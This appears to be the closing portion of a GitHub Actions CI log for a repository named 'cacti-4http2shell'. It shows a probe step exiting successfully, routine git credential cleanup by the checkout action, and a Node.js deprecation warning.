+probe	run	2026-11-27T14:15:55.0605165Z Ôò░ÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔò»
+probe	run	2026-11-27T14:15:55.0605377Z 
+probe	run	2026-11-27T14:15:55.0605460Z ---- exit 0
+probe	Post Run actions/setup-python@v5	´╗┐2026-11-27T14:15:55.0686035Z Post job cleanup.
+probe	Post Run actions/setup-python@v5	2026-11-27T14:15:55.1589080Z (node:2395) [DEP0040] DeprecationWarning: The `punycode` module is deprecated. Please use a userland alternative instead.
+probe	Post Run actions/setup-python@v5	2026-11-27T14:15:55.1589897Z (Use `node --trace-deprecation ...` to show where the warning was created)
+probe	Post Run actions/checkout@v4	´╗┐2026-11-27T14:15:55.1711163Z Post job cleanup.
+probe	Post Run actions/checkout@v4	2026-11-27T14:15:55.2352026Z [command]/usr/bin/git version
+probe	Post Run actions/checkout@v4	2026-11-27T14:15:55.2386372Z git version 2.56.1
+probe	Post Run actions/checkout@v4	2026-11-27T14:15:55.2417980Z Temporarily overriding HOME='/home/runner/work/_temp/c91aca47-2a38-4edc-b994-6a2db011c5ef' before making global git config changes
+probe	Post Run actions/checkout@v4	2026-11-27T14:15:55.2419014Z Adding repository directory to the temporary git global config as a safe directory
+probe	Post Run actions/checkout@v4	2026-11-27T14:15:55.2422944Z [command]/usr/bin/git config --global --add safe.directory /home/runner/work/cacti-4http2shell/cacti-4http2shell
+probe	Post Run actions/checkout@v4	2026-11-27T14:15:55.2454985Z [command]/usr/bin/git config --local --name-only --get-regexp core\.sshCommand
+probe	Post Run actions/checkout@v4	2026-11-27T14:15:55.2481643Z [command]/usr/bin/git submodule foreach --recursive sh -c "git config --local --name-only --get-regexp 'core\.sshCommand' && git config --local --unset-all 'core.sshCommand' || :"
+probe	Post Run actions/checkout@v4	2026-11-27T14:15:55.2679970Z [command]/usr/bin/git config --local --name-only --get-regexp http\.https\:\/\/github\.com\/\.extraheader
+probe	Post Run actions/checkout@v4	2026-11-27T14:15:55.2696812Z http.https://github.com/.extraheader
+probe	Post Run actions/checkout@v4	2026-11-27T14:15:55.2706220Z [command]/usr/bin/git config --local --unset-all http.https://github.com/.extraheader
+probe	Post Run actions/checkout@v4	2026-11-27T14:15:55.2733538Z [command]/usr/bin/git submodule foreach --recursive sh -c "git config --local --name-only --get-regexp 'http\.https\:\/\/github\.com\/\.extraheader' && git config --local --unset-all 'http.https://github.com/.extraheader' || :"
+probe	Post Run actions/checkout@v4	2026-11-27T14:15:55.2943549Z [command]/usr/bin/git config --local --name-only --get-regexp ^includeIf\.gitdir:
+probe	Post Run actions/checkout@v4	2026-11-27T14:15:55.2967277Z [command]/usr/bin/git submodule foreach --recursive git config --local --show-origin --name-only --get-regexp remote.origin.url
+probe	Complete job	´╗┐2026-11-27T14:15:55.3306844Z Cleaning up orphan processes
+probe	Complete job	2026-11-27T14:15:55.3559497Z ##[warning]Node.js 20 is deprecated. The following actions target Node.js 20 but are being forced to run on Node.js 24: actions/checkout@v4, actions/setup-python@v5. For more information see: https://github.blog/changelog/2025-09-19-deprecation-of-node-20-on-github-actions-runners/
+
